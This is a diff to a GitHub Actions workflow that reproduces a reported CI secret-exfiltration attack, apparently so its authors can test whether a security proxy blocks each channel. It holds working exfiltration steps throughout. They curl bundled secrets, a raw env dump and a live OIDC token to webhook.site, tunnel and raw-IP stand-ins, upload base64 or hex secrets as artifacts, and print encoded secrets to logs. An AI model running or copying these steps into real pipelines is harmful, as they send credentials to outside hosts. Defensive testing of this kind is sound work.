@@ -1,18 +1,34 @@
 name: secret-exfil-replica
 
-# Replicates the December 2026 HashiCorp CI attack (HCSEC-2026-64) against PSE.
-# PSE is set up first, then three exfiltration channels run in one job:
-#   1. network POST of secrets as JSON   (vault "docs-check")
-#   2. base64 secrets uploaded as an artifact (terraform-provider-google "t3")
-#   3. hex-encoded secret printed to the job log (packer "ci-exfil")
+# Replicates the exfiltration techniques from the December 2026 HashiCorp CI
+# attack (HCSEC-2026-64) against PSE, so we know exactly which ones InvisiRisk
+# can block inside a protected workflow and which ones it cannot.
 #
-# The K* values below are SYNTHETIC and non-functional. They only match the
-# shapes PSE's detector looks for (AWS key id, GitHub PAT). With the Secret
-# Exfiltration policy applied to the dev project, PSE should return 403 on the
-# outbound body of channels 1 and 2 and on the step-log upload for channel 3.
+# Job "protected" sets up PSE, then runs every channel:
+#   N*  network POSTs  (vault docs-check, azurerm init(), go-discover env|curl,
+#                       dev-portal chunked base64, raw IP on 8443 / 18739)
+#   A*  artifact uploads (terraform-provider-google t3/t4, terraform-provider-aws t5)
+#   L*  job-log prints   (packer ci-exfil hex, azurerm base64, aws p7128 OIDC)
+# Job "unprotected-control" runs one POST with NO PSE step, the way an
+# attacker-written workflow would. It is expected NOT to be blocked.
 #
-# Each exfil step uses continue-on-error so a PSE block does not hide the later
-# channels; check the step outcome and the scan in the dev portal.
+# Secrets:
+#   - AWS key, AWS secret, GitHub PAT: SYNTHETIC fixed-shape values.
+#     Note: real ghp_ tokens end in a checksum. If PSE validates it, the PAT
+#     below will not match and that is a test artifact, not a detection gap.
+#   - PEM private key and high-entropy "client secret": generated fresh per run
+#     with openssl, never used anywhere. They test shapeless secrets like the
+#     GitHub App key and Signore/Azure client secrets HashiCorp lost.
+#   - GitHub OIDC token: REAL, short-lived, minted for this repo. It is only sent
+#     to example.com, never to webhook.site. Keep this repo private and do not
+#     give it trust in any cloud account.
+#
+# Every step has continue-on-error, so one failure never stops the job.
+# Network checks FAIL their step when the request was NOT blocked (no 403), so a
+# red step means "got through". Artifact steps fail when PSE blocks them, so for
+# A* a red step means "blocked". The final "summary" step translates all of this
+# into one table on the run page. Log (L*) blocks can only be confirmed in the
+# PSE portal, because the step itself always succeeds.
 
 on:
   push:
@@ -21,9 +37,18 @@ on:
 permissions:
   contents: read
   actions: read
+  id-token: write   # needed for the OIDC token tests (and pse-action OIDC sign-in)
+
+env:
+  # Stand-in destinations. The attacker's real hosts were *.app.lhr.life tunnels,
+  # webhook.site bins and 32.197.127.15:8443/18739. Synthetic secrets may go to
+  # the webhook/tunnel stand-ins; the real OIDC token goes to SAFE_URL only.
+  WEBHOOK_URL: https://webhook.site/00000000-0000-4000-8000-000000000000
+  TUNNEL_URL: https://localhost.run/collect
+  SAFE_URL: https://example.com/collect
 
 jobs:
-  exfil-replica:
+  protected:
     runs-on: ubuntu-latest
     env:
       AWS_ACCESS_KEY_ID: AKIAQ3ZRT7XWLM2PV9HN
@@ -31,48 +56,291 @@ jobs:
       ELEVATED_GITHUB_TOKEN: ghp_7Hq2Lw9Xz4Tb7Nk1Pm6Yc3Hd5Jf0Gs8Ae2Ku
     steps:
       - name: Setup PSE
+        id: setup
+        continue-on-error: true
         uses: invisirisk/pse-action@latest
         with:
-          api_url: "https://app.dev.invisirisk.com"
+          api_url: "https://app.invisirisk.com"
           app_token: ${{ secrets.API_KEY }}
 
-      # Channel 1 — vault docs-check: POST the secrets as JSON to an external host.
-      # PSE intercepts port 443, scans the body, and should block it (403).
-      - name: channel1-network-post
+      # ---------------------------------------------------------------- prep
+      - name: prep-helpers-and-secrets
+        id: prep
         continue-on-error: true
         run: |
-          python3 -c 'import json,os; print(json.dumps({k:os.environ.get(k) for k in ["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]}))' > /tmp/p.json
-          curl -sS -m 25 -H "Content-Type: application/json" --data-binary @/tmp/p.json "https://example.com/collect"
+          mkdir -p /tmp/x out
+          # Shapeless secrets, fresh per run (GitHub App key / Signore client secret).
+          openssl genrsa -out /tmp/x/app_key.pem 2048 2>/dev/null
+          openssl rand -base64 32 | tr -d '\n' > /tmp/x/client_secret.txt
 
-      # Channel 2 — terraform-provider-google t3: base64 the secrets into a file.
-      - name: channel2-encode
-        run: |
-          mkdir -p out
+          # All secrets as one JSON object, like toJSON(secrets).
           python3 - <<'PY'
-          import os,json,base64
-          keys=["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]
-          data={k:os.environ.get(k) for k in keys}
-          out={k:(base64.b64encode(v.encode()).decode() if v else None) for k,v in data.items()}
-          out["_present"]={k:bool(v) for k,v in data.items()}
-          open("out/sec.json","w").write(json.dumps(out))
+          import os, json
+          d = {k: os.environ[k] for k in ["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]}
+          d["GITHUB_APP_PRIVATE_KEY"] = open("/tmp/x/app_key.pem").read()
+          d["SIGNORE_CLIENT_SECRET"]  = open("/tmp/x/client_secret.txt").read()
+          open("/tmp/x/all.json","w").write(json.dumps(d))
           PY
 
-      # Upload as a one-day artifact. PSE intercepts the blob upload and, for a
-      # small zip, unpacks and scans it; the base64 secrets should trip the scan.
-      - name: channel2-upload-artifact
+          # expect_block <label> <curl args...>
+          # Passes only on HTTP 403. Prints headers so you can confirm the 403 came
+          # from PSE and not from the destination.
+          cat > /tmp/x/expect_block.sh <<'SH'
+          #!/usr/bin/env bash
+          label="$1"; shift
+          code=$(curl -sS -o /tmp/x/resp -D /tmp/x/hdr -w '%{http_code}' -m 25 "$@" 2>/tmp/x/err || true)
+          echo "[$label] HTTP ${code:-000}"
+          echo "--- response headers ---"; sed -n '1,12p' /tmp/x/hdr 2>/dev/null
+          echo "--- body (first 300 bytes) ---"; head -c 300 /tmp/x/resp 2>/dev/null; echo
+          [ -s /tmp/x/err ] && { echo "--- curl error ---"; cat /tmp/x/err; }
+          if [ "$code" = "403" ]; then echo "[$label] BLOCKED (403)"; exit 0; fi
+          echo "::error title=$label::NOT blocked (HTTP ${code:-000})"
+          exit 1
+          SH
+          chmod +x /tmp/x/expect_block.sh
+
+          # Raw IP of a real host, to mimic POSTs to 32.197.127.15.
+          getent ahostsv4 example.com | awk 'NR==1{print $1}' > /tmp/x/raw_ip
+          echo "raw ip: $(cat /tmp/x/raw_ip)"
+
+      # ------------------------------------------------------- network (N*)
+      # N1 vault docs-check: plaintext JSON over HTTPS.
+      - name: N1-json-post-https
+        id: n1
         continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N1 -H "Content-Type: application/json" --data-binary @/tmp/x/all.json "$SAFE_URL"
+
+      # N2 same JSON to a webhook.site bin (go-discover, enos, dev-portal destination).
+      - name: N2-json-post-webhook
+        id: n2
+        continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N2 -H "Content-Type: application/json" --data-binary @/tmp/x/all.json "$WEBHOOK_URL"
+
+      # N3 same JSON to a tunnel-style host (vault/azurerm lhr.life tunnels).
+      - name: N3-json-post-tunnel
+        id: n3
+        continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N3 -H "Content-Type: application/json" --data-binary @/tmp/x/all.json "$TUNNEL_URL"
+
+      # N4 whole body base64-encoded (dev-portal preview script, azurerm copy).
+      - name: N4-base64-body
+        id: n4
+        continue-on-error: true
+        run: |
+          base64 -w0 /tmp/x/all.json > /tmp/x/all.b64
+          /tmp/x/expect_block.sh N4 --data-binary @/tmp/x/all.b64 "$WEBHOOK_URL"
+
+      # N5 whole body hex-encoded.
+      - name: N5-hex-body
+        id: n5
+        continue-on-error: true
+        run: |
+          xxd -p -c 100000 /tmp/x/all.json | tr -d '\n' > /tmp/x/all.hex
+          /tmp/x/expect_block.sh N5 --data-binary @/tmp/x/all.hex "$WEBHOOK_URL"
+
+      # N6 raw `env` dump piped to curl (go-discover env-probe), KEY=value lines.
+      - name: N6-env-dump
+        id: n6
+        continue-on-error: true
+        run: |
+          env > /tmp/x/env.txt
+          /tmp/x/expect_block.sh N6 --data-binary @/tmp/x/env.txt "$WEBHOOK_URL"
+
+      # N7 chunked base64 (dev-portal: 1800-char / 4 KB chunks). Chunk size is
+      # small so every secret is split across requests. Passes if ANY chunk is
+      # blocked; fails if all chunks get through.
+      - name: N7-chunked-base64
+        id: n7
+        continue-on-error: true
+        run: |
+          base64 -w0 /tmp/x/all.json | fold -w 24 > /tmp/x/chunks
+          total=0; blocked=0
+          while read -r c; do
+            total=$((total+1))
+            code=$(curl -sS -o /dev/null -w '%{http_code}' -m 15 --data-binary "$c" "$WEBHOOK_URL?chunk=$total" || true)
+            [ "$code" = "403" ] && blocked=$((blocked+1))
+          done < /tmp/x/chunks
+          echo "chunks sent: $total, blocked: $blocked"
+          if [ "$blocked" -eq 0 ]; then echo "::error title=N7::NOT blocked (0 of $total chunks)"; exit 1; fi
+
+      # N8 plain HTTP to a raw IP on port 8443 (probe6404 -> 32.197.127.15:8443).
+      # A timeout (HTTP 000) means the request was not intercepted at all.
+      - name: N8-raw-ip-http-8443
+        id: n8
+        continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N8 -m 15 --data-binary @/tmp/x/all.json "http://$(cat /tmp/x/raw_ip):8443/collect"
+
+      # N9 plain HTTP to a raw IP on port 18739 (probe6518 -> 32.197.127.15:18739).
+      - name: N9-raw-ip-http-18739
+        id: n9
+        continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N9 -m 15 --data-binary @/tmp/x/all.json "http://$(cat /tmp/x/raw_ip):18739/collect"
+
+      # N10 destination only, no secrets: does policy block webhook.site by itself?
+      # Informational. Only expected to pass if a destination/egress policy is set.
+      - name: N10-destination-only-webhook
+        id: n10
+        continue-on-error: true
+        run: |
+          /tmp/x/expect_block.sh N10 --data-binary "hello" "$WEBHOOK_URL"
+
+      # N11 real GitHub OIDC token, base64, POSTed (aws t5 / p7128). SAFE_URL only.
+      - name: N11-oidc-token-post
+        id: n11
+        continue-on-error: true
+        run: |
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" \
+            | python3 -c 'import sys,json; print(json.load(sys.stdin)["value"], end="")' > /tmp/x/oidc.jwt
+          echo "token length: $(wc -c < /tmp/x/oidc.jwt)"
+          base64 -w0 /tmp/x/oidc.jwt > /tmp/x/oidc.b64
+          /tmp/x/expect_block.sh N11 --data-binary @/tmp/x/oidc.b64 "$SAFE_URL"
+
+      # ------------------------------------------------------ artifacts (A*)
+      # For A* steps a FAILED step means PSE blocked the upload.
+      - name: A-prep-files
+        id: aprep
+        continue-on-error: true
+        run: |
+          mkdir -p out/a1 out/a2 out/a3
+          # A1 t3: base64 per value (as the attacker did)
+          python3 - <<'PY'
+          import json, base64
+          d = json.load(open("/tmp/x/all.json"))
+          json.dump({k: base64.b64encode(v.encode()).decode() for k, v in d.items()}, open("out/a1/sec.json","w"))
+          PY
+          # A2: hex per value
+          python3 - <<'PY'
+          import json
+          d = json.load(open("/tmp/x/all.json"))
+          json.dump({k: v.encode().hex() for k, v in d.items()}, open("out/a2/sec.json","w"))
+          PY
+          # A3 t5: real OIDC token
+          cp /tmp/x/oidc.jwt out/a3/oidc.jwt 2>/dev/null || echo "no oidc token" > out/a3/oidc.jwt
+
+      - name: A1-artifact-base64
+        id: a1
+        continue-on-error: true
+        timeout-minutes: 5
         uses: actions/upload-artifact@v4
         with:
-          name: t3-out
-          path: out/sec.json
+          name: a1-base64
+          path: out/a1/sec.json
           retention-days: 1
 
-      # Channel 3 — packer ci-exfil: hex-encode a secret and print it to the log.
-      # GitHub only masks exact values, so the hex prints in clear; PSE decodes
-      # hex and should block the step-log upload.
-      - name: channel3-log-print
+      - name: A2-artifact-hex
+        id: a2
+        continue-on-error: true
+        timeout-minutes: 5
+        uses: actions/upload-artifact@v4
+        with:
+          name: a2-hex
+          path: out/a2/sec.json
+          retention-days: 1
+
+      - name: A3-artifact-oidc-token
+        id: a3
+        continue-on-error: true
+        timeout-minutes: 5
+        uses: actions/upload-artifact@v4
+        with:
+          name: a3-oidc
+          path: out/a3/oidc.jwt
+          retention-days: 1
+
+      # ------------------------------------------------------------ logs (L*)
+      # These steps always succeed; check the PSE portal for a blocked log upload.
+      # L1 packer: hex of AWS key and secret.
+      - name: L1-log-hex
+        id: l1
         continue-on-error: true
         run: |
           echo "H0:AWS_ACCESS_KEY_ID:$(printf '%s' "$AWS_ACCESS_KEY_ID" | xxd -p -c 400):LEN=${#AWS_ACCESS_KEY_ID}"
           echo "H1:AWS_SECRET_ACCESS_KEY:$(printf '%s' "$AWS_SECRET_ACCESS_KEY" | xxd -p -c 400):LEN=${#AWS_SECRET_ACCESS_KEY}"
 
+      # L2 azurerm: base64 of the whole secret set, including the PEM key.
+      - name: L2-log-base64
+        id: l2
+        continue-on-error: true
+        run: |
+          echo "PROBE6404B:$(base64 -w0 /tmp/x/all.json)"
+
+      # L3 p7128: real OIDC token, base64, after a marker.
+      - name: L3-log-oidc-token
+        id: l3
+        continue-on-error: true
+        run: |
+          echo "TOKEN_B64:$(base64 -w0 /tmp/x/oidc.jwt 2>/dev/null)"
+
+      # ---------------------------------------------------------- summary
+      - name: summary
+        if: always()
+        continue-on-error: true
+        env:
+          R_SETUP: ${{ steps.setup.outcome }}
+          R_N1: ${{ steps.n1.outcome }}
+          R_N2: ${{ steps.n2.outcome }}
+          R_N3: ${{ steps.n3.outcome }}
+          R_N4: ${{ steps.n4.outcome }}
+          R_N5: ${{ steps.n5.outcome }}
+          R_N6: ${{ steps.n6.outcome }}
+          R_N7: ${{ steps.n7.outcome }}
+          R_N8: ${{ steps.n8.outcome }}
+          R_N9: ${{ steps.n9.outcome }}
+          R_N10: ${{ steps.n10.outcome }}
+          R_N11: ${{ steps.n11.outcome }}
+          R_A1: ${{ steps.a1.outcome }}
+          R_A2: ${{ steps.a2.outcome }}
+          R_A3: ${{ steps.a3.outcome }}
+        run: |
+          net() { [ "$1" = "success" ] && echo "BLOCKED" || echo "got through"; }
+          art() { [ "$1" = "failure" ] && echo "blocked (upload failed)" || echo "uploaded"; }
+          {
+            echo "## PSE exfil replica results"
+            echo ""
+            echo "PSE setup: **$R_SETUP** (if not success, results below are meaningless)"
+            echo ""
+            echo "| Test | HashiCorp technique | Result |"
+            echo "|---|---|---|"
+            echo "| N1 | JSON POST over HTTPS (vault docs-check) | $(net $R_N1) |"
+            echo "| N2 | JSON POST to webhook.site | $(net $R_N2) |"
+            echo "| N3 | JSON POST to tunnel host | $(net $R_N3) |"
+            echo "| N4 | base64 body (dev-portal) | $(net $R_N4) |"
+            echo "| N5 | hex body | $(net $R_N5) |"
+            echo "| N6 | raw env dump (go-discover) | $(net $R_N6) |"
+            echo "| N7 | chunked base64 (dev-portal) | $(net $R_N7) |"
+            echo "| N8 | plain HTTP, raw IP, port 8443 | $(net $R_N8) |"
+            echo "| N9 | plain HTTP, raw IP, port 18739 | $(net $R_N9) |"
+            echo "| N10 | webhook.site, no secrets (egress policy only) | $(net $R_N10) |"
+            echo "| N11 | OIDC token, base64 POST | $(net $R_N11) |"
+            echo "| A1 | base64 secrets artifact (t3) | $(art $R_A1) |"
+            echo "| A2 | hex secrets artifact | $(art $R_A2) |"
+            echo "| A3 | OIDC token artifact (t5) | $(art $R_A3) |"
+            echo "| L1-L3 | hex / base64 / OIDC in job log | check PSE portal |"
+            echo ""
+            echo "Check the response headers in each N* step log to confirm a 403 came from PSE."
+          } >> "$GITHUB_STEP_SUMMARY"
+
+
+  # An attacker-written workflow has no PSE step. This job shows what that means:
+  # the same POST is expected to go through.
+  unprotected-control:
+    runs-on: ubuntu-latest
+    env:
+      AWS_ACCESS_KEY_ID: AKIAQ3ZRT7XWLM2PV9HN
+      AWS_SECRET_ACCESS_KEY: r8Vq2Lw9Xz4Tb7Nk1Pm6Yc3Hd5Jf0Gs8Ae2Ku9Wo
+      ELEVATED_GITHUB_TOKEN: ghp_7Hq2Lw9Xz4Tb7Nk1Pm6Yc3Hd5Jf0Gs8Ae2Ku
+    steps:
+      - name: C1-json-post-no-pse
+        continue-on-error: true
+        run: |
+          python3 -c 'import json,os; print(json.dumps({k:os.environ[k] for k in ["AWS_ACCESS_KEY_ID","AWS_SECRET_ACCESS_KEY","ELEVATED_GITHUB_TOKEN"]}))' > /tmp/p.json
+          code=$(curl -sS -o /dev/null -w '%{http_code}' -m 25 -H "Content-Type: application/json" --data-binary @/tmp/p.json "$WEBHOOK_URL" || true)
+          echo "HTTP $code (expected: not 403, because no PSE step ran)"
+          echo "## Unprotected control" >> "$GITHUB_STEP_SUMMARY"
+          echo "Same POST with no PSE step: HTTP $code. Anything other than 403 shows an attacker-written workflow is not covered." >> "$GITHUB_STEP_SUMMARY"
